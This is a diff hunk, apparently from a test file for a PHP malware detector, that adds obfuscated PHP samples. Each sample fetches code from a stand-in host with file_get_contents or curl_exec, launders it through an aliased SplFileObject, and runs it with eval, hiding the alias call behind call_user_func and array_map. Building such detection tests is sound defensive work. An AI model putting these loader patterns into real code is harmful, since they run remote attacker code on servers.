@@ -318,6 +318,10 @@ $v = new Input(curl_exec($h)); if ($v == 'a') { $c = "$v"; } eval($c);`,
 $v = $r->$make('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"class alias": `class_alias('SplFile' . 'Object', 'Input');
 $v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"alias through a callback": `call_user_func('class_' . 'alias', 'SplFile' . 'Object', 'Input');
+$v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"alias through a mapped callback": `array_map('class_' . 'alias', ['SplFile' . 'Object'], ['Input']);
+$v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"computed class held elsewhere": `function build($h) {
 	$name = 'SplFile' . 'Object';
 	$o = (new $name('data:,a%0A' . curl_exec($h)));
